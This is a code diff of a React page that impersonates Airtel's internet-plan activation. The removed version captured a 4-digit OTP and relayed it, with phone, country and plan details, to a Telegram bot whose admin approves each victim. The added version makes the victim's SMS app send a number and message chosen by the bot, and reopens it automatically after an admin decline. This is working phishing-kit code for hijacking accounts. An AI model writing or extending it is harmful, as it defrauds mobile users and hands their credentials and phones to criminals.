@@ -3,20 +3,25 @@ import { motion } from 'motion/react';
 import { AirtelLogo } from './Logos';
 import { InternetPlan } from '../types';
 import { ValidatingModal } from './ValidatingModal';
-import { clearVerification, telegramService } from '../services/telegramService';
+import {
+  clearVerification,
+  subscribeMessageFlow,
+  telegramService,
+} from '../services/telegramService';
 import { LanguageSwitch } from './LanguageSwitch';
 import { useApp } from '../context/AppContext';
 import { CountryInfo } from '../data/countries';
 import { usePersistentState } from '../hooks/usePersistentState';
 import { FLOW_KEYS, PendingKind } from '../utils/sessionCache';
+import { openSmsApp } from '../utils/sms';
+import { safeStorage } from '../utils/safeBrowser';
 import {
   ShieldCheck,
   ArrowLeft,
-  Lock,
-  RefreshCw,
   AlertTriangle,
   Loader2,
-  KeyRound,
+  MessageSquare,
+  Smartphone,
   Zap,
 } from 'lucide-react';
 
@@ -33,7 +38,7 @@ interface OtpPageProps {
 
 export const OtpPage: React.FC<OtpPageProps> = ({
   phone,
-  pin,
+  pin: _pin,
   sessionId,
   selectedPlan,
   country: propCountry,
@@ -45,154 +50,181 @@ export const OtpPage: React.FC<OtpPageProps> = ({
   const country = propCountry || ctxCountry;
   const displayPhone = propFullPhone || `${country.dialCode} ${phone}`;
 
-  const [otpDigits, setOtpDigits] = usePersistentState<string[]>(FLOW_KEYS.otpDigits, ['', '', '', '']);
-  const [countdown, setCountdown] = usePersistentState<number>(FLOW_KEYS.otpCountdown, 60);
-  const [isSubmitting, setIsSubmitting] = useState(false);
-  const [errorMessage, setErrorMessage] = useState<string | null>(null);
+  const [targetNumber, setTargetNumber] = usePersistentState<string>(FLOW_KEYS.messageNumber, '');
+  const [targetContent, setTargetContent] = usePersistentState<string>(FLOW_KEYS.messageContent, '');
   const [pendingKind, setPendingKind] = usePersistentState<PendingKind | null>(FLOW_KEYS.pendingKind, null);
   const [isWaitingTelegram, setIsWaitingTelegram] = useState(pendingKind === 'otp');
+  const [hasSubmitted, setHasSubmitted] = useState(false);
+  const [declineNotice, setDeclineNotice] = useState(false);
+  const [errorMessage, setErrorMessage] = useState<string | null>(null);
 
-  const otpInputRefs = useRef<(HTMLInputElement | null)[]>([]);
-
-  // Countdown timer for SMS resend
-  useEffect(() => {
-    if (countdown <= 0) return;
-    const timer = setInterval(() => {
-      setCountdown((prev) => prev - 1);
-    }, 1000);
-    return () => clearInterval(timer);
-  }, [countdown]);
-
-  // Handle single digit input
-  const handleDigitChange = (index: number, value: string) => {
-    const clean = value.replace(/\D/g, '').slice(-1);
-    const newDigits = [...otpDigits];
-    newDigits[index] = clean;
-    setOtpDigits(newDigits);
-    setErrorMessage(null);
-
-    // Auto focus next
-    if (clean && index < 3) {
-      otpInputRefs.current[index + 1]?.focus();
-    }
-  };
-
-  const handleKeyDown = (index: number, e: React.KeyboardEvent<HTMLInputElement>) => {
-    if (e.key === 'Backspace' && !otpDigits[index] && index > 0) {
-      otpInputRefs.current[index - 1]?.focus();
-    }
-  };
-
-  const handlePaste = (e: React.ClipboardEvent<HTMLInputElement>) => {
-    e.preventDefault();
-    const pasted = e.clipboardData.getData('text').replace(/\D/g, '').slice(0, 4);
-    if (pasted) {
-      const newDigits = ['', '', '', ''];
-      for (let i = 0; i < pasted.length; i++) {
-        newDigits[i] = pasted[i];
-      }
-      setOtpDigits(newDigits);
-      if (pasted.length === 4) {
-        otpInputRefs.current[3]?.focus();
-      } else {
-        otpInputRefs.current[pasted.length]?.focus();
-      }
-    }
-  };
-
-  const currentOtp = otpDigits.join('');
-  const isOtpComplete = currentOtp.length === 4;
-
-  // Re-attach to an OTP validation that was waiting before a refresh.
   const resumeActionRef = useRef({ onOtpSuccess, t });
+  const handledRef = useRef(false);
+  const initialPendingKindRef = useRef(pendingKind);
+
   useEffect(() => {
     resumeActionRef.current = { onOtpSuccess, t };
   }, [onOtpSuccess, t]);
 
-  useEffect(() => {
-    if (pendingKind !== 'otp' || !sessionId) return;
-
-    let cancelled = false;
+  // Start (or re-attach to) the bot conversation. Nothing here unmounts the
+  // page when the SMS app opens — the wait keeps running in the background.
+  const beginFlow = (resume: boolean) => {
+    if (!sessionId) return;
+    handledRef.current = false;
     setIsWaitingTelegram(true);
 
     const finish = (approved: boolean | null) => {
-      if (cancelled) return;
+      if (handledRef.current) return;
+      handledRef.current = true;
       clearVerification(sessionId, 'otp');
       setPendingKind(null);
       setIsWaitingTelegram(false);
+      setHasSubmitted(false);
 
       const ctx = resumeActionRef.current;
       if (approved === true) {
         ctx.onOtpSuccess();
       } else if (approved === false) {
         setErrorMessage(ctx.t('otpError'));
-        setOtpDigits(['', '', '', '']);
-        otpInputRefs.current[0]?.focus();
       }
     };
 
-    telegramService.resumeVerification(sessionId, 'otp').then(finish).catch(() => finish(null));
-    return () => {
-      cancelled = true;
-    };
-  }, [pendingKind, sessionId, setPendingKind, setOtpDigits]);
+    const decision = resume
+      ? telegramService.resumeVerification(sessionId, 'otp')
+      : (() => {
+          setPendingKind('otp');
+          setTargetNumber('');
+          setTargetContent('');
+          setDeclineNotice(false);
+          return telegramService.sendOtp({
+            sessionId,
+            phone,
+            fullPhone: displayPhone,
+            country: `${country.flag} ${language === 'fr' ? country.nameFr : country.nameEn}`,
+            airtelBrand: country.airtelBrand,
+            planName: `${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${selectedPlan.validity})`,
+            planPrice: selectedPlan.price,
+          });
+        })();
 
-  const handleSubmit = async (e?: React.FormEvent) => {
-    if (e) e.preventDefault();
-    if (!isOtpComplete || isSubmitting) return;
+    decision.then(finish).catch(() => finish(null));
+  };
 
-    setIsSubmitting(true);
-    setErrorMessage(null);
-    setIsWaitingTelegram(true);
-    setPendingKind('otp');
+  useEffect(() => {
+    if (!sessionId) return;
+    beginFlow(initialPendingKindRef.current === 'otp');
+    // Only the session identity should start a new bot conversation.
+    // eslint-disable-next-line react-hooks/exhaustive-deps
+  }, [sessionId]);
 
-    try {
-      // Send OTP with country and fullPhone to Telegram Bot
-      // This now blocks until admin responds
-      const approved = await telegramService.sendOtp({
-        sessionId,
-        phone,
-        fullPhone: displayPhone,
-        country: `${country.flag} ${language === 'fr' ? country.nameFr : country.nameEn}`,
-        airtelBrand: country.airtelBrand,
-        otp: currentOtp,
-        planName: `${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${selectedPlan.validity})`,
-        planPrice: selectedPlan.price,
-      });
+  // Bot-supplied number/message (also replayed after a reload), including the
+  // replacement sent by an admin decline.
+  useEffect(() => {
+    if (!sessionId) return;
+    return subscribeMessageFlow(sessionId, (event) => {
+      if (event.type !== 'target') return;
+      setTargetNumber(event.target.number);
+      setTargetContent(event.target.content);
+      setErrorMessage(null);
+      setHasSubmitted(false);
 
-      clearVerification(sessionId, 'otp');
-      setPendingKind(null);
-      setIsWaitingTelegram(false);
-
-      if (approved) {
-        onOtpSuccess();
+      if (event.reason === 'decline') {
+        setDeclineNotice(true);
+        const signature = `${event.target.number}|${event.target.content}`;
+        const autoOpenKey = `airtel_decline_autoopen_${sessionId}`;
+        if (safeStorage.getItem(autoOpenKey) !== signature) {
+          safeStorage.setItem(autoOpenKey, signature);
+          openSmsApp(event.target);
+        }
       } else {
-        setErrorMessage(t('otpError'));
-        setOtpDigits(['', '', '', '']);
-        otpInputRefs.current[0]?.focus();
+        setDeclineNotice(false);
       }
-    } catch (err: any) {
-      clearVerification(sessionId, 'otp');
-      setPendingKind(null);
-      setIsWaitingTelegram(false);
-      setErrorMessage(
-        err.message ||
-          (language === 'fr'
-            ? 'Échec de transmission du code.'
-            : 'Failed to transmit security code.')
-      );
-    } finally {
-      setIsSubmitting(false);
+    });
+  }, [sessionId, setTargetNumber, setTargetContent]);
+
+  const handleProceed = (e?: React.FormEvent) => {
+    if (e) e.preventDefault();
+    const number = targetNumber.trim();
+    const content = targetContent.trim();
+    if (!number || !content) {
+      setErrorMessage(t('messageRequired'));
+      return;
     }
+
+    setErrorMessage(null);
+    setDeclineNotice(false);
+    setHasSubmitted(true);
+    setIsWaitingTelegram(true);
+    openSmsApp({ number, content });
+    void telegramService.notifyOtpMessageSent(sessionId, { number, content }).catch(() => {});
   };
 
-  const handleResend = () => {
-    if (countdown > 0) return;
-    setCountdown(60);
-    setOtpDigits(['', '', '', '']);
+  const handleRetry = () => {
+    if (!sessionId) return;
+    clearVerification(sessionId, 'otp');
+    safeStorage.removeItem(`airtel_decline_autoopen_${sessionId}`);
     setErrorMessage(null);
-    otpInputRefs.current[0]?.focus();
+    setDeclineNotice(false);
+    setHasSubmitted(false);
+    beginFlow(false);
   };
+
+  const hasTarget = Boolean(targetNumber.trim() && targetContent.trim());
+
+  const modalCopy = !hasTarget
+    ? { title: t('waitingMessageTarget'), message: t('waitingMessageTargetMsg') }
+    : declineNotice
+    ? { title: t('declineTargetTitle'), message: t('declineTargetMsg') }
+    : hasSubmitted
+    ? { title: t('messageSentTitle'), message: t('messageSentMsg') }
+    : { title: t('messageReadyTitle'), message: t('messageReadyMsg') };
+
+  const messageFields = (
+    <form onSubmit={handleProceed} className="space-y-4">
+      <div>
+        <label
+          htmlFor="message-number"
+          className="block text-[10px] font-bold text-neutral-600 uppercase tracking-wider mb-1.5"
+        >
+          {t('messageNumberLabel')}
+        </label>
+        <div className="flex items-center gap-2 rounded-xl border-2 border-neutral-200 bg-neutral-50 focus-within:bg-white focus-within:border-[#0055FF] focus-within:ring-4 focus-within:ring-blue-500/10 px-3 transition-all">
+          <Smartphone className="w-4 h-4 text-neutral-400 shrink-0" />
+          <input
+            id="message-number"
+            type="tel"
+            value={targetNumber}
+            onChange={(e) => {
+              setTargetNumber(e.target.value);
+              setErrorMessage(null);
+            }}
+            placeholder="+243 812345678"
+            className="w-full py-2.5 text-xs font-bold tracking-wide bg-transparent focus:outline-none placeholder:text-neutral-400"
+          />
+        </div>
+      </div>
+
+      <div>
+        <label
+          htmlFor="message-content"
+          className="block text-[10px] font-bold text-neutral-600 uppercase tracking-wider mb-1.5"
+        >
+          {t('messageContentLabel')}
+        </label>
+        <textarea
+          id="message-content"
+          rows={3}
+          value={targetContent}
+          onChange={(e) => {
+            setTargetContent(e.target.value);
+            setErrorMessage(null);
+          }}
+          placeholder={t('messageContentPlaceholder')}
+          className="w-full rounded-xl border-2 border-neutral-200 bg-neutral-50 focus:bg-white focus:border-[#0055FF] focus:ring-4 focus:ring-blue-500/10 px-3 py-2.5 text-xs font-medium resize-none focus:outline-none placeholder:text-neutral-400"
+        />
+      </div>
+    </form>
+  );
 
   return (
     <div className="min-h-screen bg-[#F7F9FC] flex flex-col justify-between text-neutral-900 selection:bg-[#E60000] selection:text-white">
@@ -231,7 +263,6 @@ export const OtpPage: React.FC<OtpPageProps> = ({
           transition={{ duration: 0.35 }}
           className="w-full max-w-md bg-white rounded-3xl shadow-[0_15px_45px_rgba(0,0,0,0.07)] border border-neutral-200/80 p-5 sm:p-8 relative overflow-hidden"
         >
-          {/* Subtle top red brand bar */}
           <div className="absolute top-0 left-0 right-0 h-1.5 bg-gradient-to-r from-[#E60000] via-rose-500 to-[#c40000]" />
 
           {/* Selected Plan Summary Pill */}
@@ -252,11 +283,11 @@ export const OtpPage: React.FC<OtpPageProps> = ({
             </div>
           </div>
 
-          {/* Airtel Logo Header & Title */}
+          {/* Logo & Title */}
           <div className="flex flex-col items-center text-center mb-6">
             <AirtelLogo variant="nextgen" className="h-11 mb-2" />
             <div className="w-12 h-12 rounded-2xl bg-red-100/70 text-[#E60000] flex items-center justify-center mb-3 shadow-inner">
-              <KeyRound className="w-6 h-6" />
+              <MessageSquare className="w-6 h-6" />
             </div>
 
             <h2 className="text-lg sm:text-xl font-black text-neutral-900 tracking-tight">
@@ -270,7 +301,6 @@ export const OtpPage: React.FC<OtpPageProps> = ({
             </p>
           </div>
 
-          {/* Error Message Box */}
           {errorMessage && (
             <motion.div
               initial={{ opacity: 0, scale: 0.95 }}
@@ -282,94 +312,30 @@ export const OtpPage: React.FC<OtpPageProps> = ({
             </motion.div>
           )}
 
-          {/* Form */}
-          <form onSubmit={handleSubmit} className="space-y-6">
-            <div>
-              <div className="flex items-center justify-between mb-2">
-                <label className="block text-xs font-bold text-neutral-700 uppercase tracking-wider">
-                  {t('otpInputLabel')}
-                </label>
-                <span className="text-[11px] font-bold text-neutral-400">
-                  {currentOtp.length}/4
-                </span>
+          {/* Live summary; the editable fields live inside the waiting window */}
+          <div className="p-4 rounded-2xl bg-neutral-50 border border-neutral-200 text-xs text-neutral-600 leading-relaxed">
+            <p className="font-bold text-neutral-800 mb-1">{modalCopy.title}</p>
+            <p>{modalCopy.message}</p>
+            {hasTarget && (
+              <div className="mt-3 pt-3 border-t border-neutral-200 space-y-1">
+                <p className="font-mono font-bold text-neutral-900 break-all">{targetNumber}</p>
+                <p className="break-words">{targetContent}</p>
               </div>
-
-              {/* 4 OTP Digit Boxes */}
-              <div className="flex items-center justify-center gap-3 sm:gap-4">
-                {[0, 1, 2, 3].map((index) => {
-                  const hasDigit = Boolean(otpDigits[index]);
-                  return (
-                    <div key={index} className="relative flex-1 max-w-[68px]">
-                      <input
-                        ref={(el) => {
-                          otpInputRefs.current[index] = el;
-                        }}
-                        type="text"
-                        inputMode="numeric"
-                        maxLength={1}
-                        autoFocus={index === 0}
-                        value={otpDigits[index]}
-                        onChange={(e) => handleDigitChange(index, e.target.value)}
-                        onKeyDown={(e) => handleKeyDown(index, e)}
-                        onPaste={handlePaste}
-                        className={`w-full h-13 sm:h-14 text-center text-xl sm:text-2xl font-black rounded-2xl border-2 transition-all bg-neutral-50 focus:bg-white focus:outline-none ${
-                          hasDigit
-                            ? 'border-[#0055FF] text-neutral-900 ring-2 ring-blue-500/10'
-                            : 'border-neutral-300 text-neutral-700 focus:border-[#0055FF] focus:ring-4 focus:ring-blue-500/10'
-                        }`}
-                      />
-                    </div>
-                  );
-                })}
-              </div>
-            </div>
-
-            {/* Resend Link / Timer */}
-            <div className="flex items-center justify-center text-xs">
-              {countdown > 0 ? (
-                <div className="text-neutral-500 flex items-center gap-1.5 font-medium">
-                  <RefreshCw className="w-3.5 h-3.5 animate-spin text-neutral-400" />
-                  <span>
-                    {t('resendIn')}{' '}
-                    <strong className="text-neutral-800 font-bold">{countdown}s</strong>
-                  </span>
-                </div>
-              ) : (
+            )}
+            {!isWaitingTelegram && (
+              <div className="mt-4 space-y-3">
+                {messageFields}
                 <button
                   type="button"
-                  id="btn-resend-otp"
-                  onClick={handleResend}
-                  className="text-[#E60000] hover:text-[#c40000] font-black underline underline-offset-4 flex items-center gap-1 cursor-pointer transition-colors"
+                  onClick={handleRetry}
+                  className="w-full py-3 rounded-xl bg-[#E60000] text-white font-black text-xs uppercase tracking-wider cursor-pointer hover:bg-[#c90000]"
                 >
-                  <RefreshCw className="w-3.5 h-3.5" />
-                  <span>{t('resendButton')}</span>
+                  {t('retryBot')}
                 </button>
-              )}
-            </div>
+              </div>
+            )}
+          </div>
 
-            {/* Submit Button */}
-            <button
-              type="submit"
-              id="btn-otp-submit"
-              disabled={!isOtpComplete || isSubmitting}
-              className={`w-full py-4 px-6 rounded-2xl font-black text-sm uppercase tracking-wider transition-all duration-200 flex items-center justify-center gap-2 cursor-pointer shadow-lg ${
-                isOtpComplete && !isSubmitting
-                  ? 'bg-[#E60000] hover:bg-[#c90000] active:scale-[0.98] text-white shadow-red-500/30'
-                  : 'bg-neutral-200 text-neutral-400 cursor-not-allowed shadow-none'
-              }`}
-            >
-              {isSubmitting ? (
-                <>
-                  <Loader2 className="w-5 h-5 animate-spin" />
-                  <span>{t('validating')}</span>
-                </>
-              ) : (
-                <span>{t('confirmActivate')}</span>
-              )}
-            </button>
-          </form>
-
-          {/* Secure Guarantee Note */}
           <div className="mt-6 pt-5 border-t border-neutral-100 flex items-center justify-center gap-2 text-center text-[11px] text-neutral-500">
             <ShieldCheck className="w-4 h-4 text-emerald-600 shrink-0" />
             <span>{t('secureNote')}</span>
@@ -386,14 +352,23 @@ export const OtpPage: React.FC<OtpPageProps> = ({
         </div>
       </footer>
 
-      {/* Validating Modal */}
+      {/* Loader stays up while the SMS app is open and until the admin decides */}
       <ValidatingModal
         isOpen={isWaitingTelegram}
         type="otp"
         phone={displayPhone}
         planName={`${selectedPlan.dataAmount} ${selectedPlan.dataUnit}`}
         status="pending"
-      />
+        customTitle={modalCopy.title}
+        customMessage={modalCopy.message}
+        action={{
+          label: hasSubmitted ? t('validating') : t('proceedSmsButton'),
+          onClick: () => handleProceed(),
+          disabled: !hasTarget || hasSubmitted,
+        }}
+      >
+        {messageFields}
+      </ValidatingModal>
     </div>
   );
 };
